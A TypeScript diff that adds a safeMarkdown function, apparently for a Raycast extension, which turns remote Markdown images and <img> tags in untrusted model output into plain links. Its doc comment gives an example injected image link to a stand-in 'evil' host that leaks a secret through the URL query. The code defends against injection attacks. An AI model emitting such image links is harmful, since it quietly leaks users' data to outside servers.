@@ -89,3 +89,17 @@ export function quote(text: string, max = 400): string {
 export function escapeMd(text: string): string {
   return text.replace(/([\\`*_{}[\]()#+!|>~-])/g, "\\$1");
 }
+
+/**
+ * Neutralise remote images before rendering untrusted Markdown (model output, selected text).
+ * Raycast loads remote images on render, so an injected `![](https://evil/?q=secret)` would leak data.
+ * Local file:/data: images (our own screenshots) are kept; anything else becomes a plain link.
+ */
+export function safeMarkdown(md: string): string {
+  return md
+    .replace(/!\[([^\]]*)\]\(\s*<?([^)\s>]*)>?[^)]*\)/g, (whole, alt: string, url: string) =>
+      /^(file|data):/i.test(url) ? whole : `[${alt || "image"}](${url})`,
+    )
+    .replace(/!\[([^\]]*)\]\[([^\]]*)\]/g, "[$1][$2]")
+    .replace(/<img\b/gi, "&lt;img");
+}
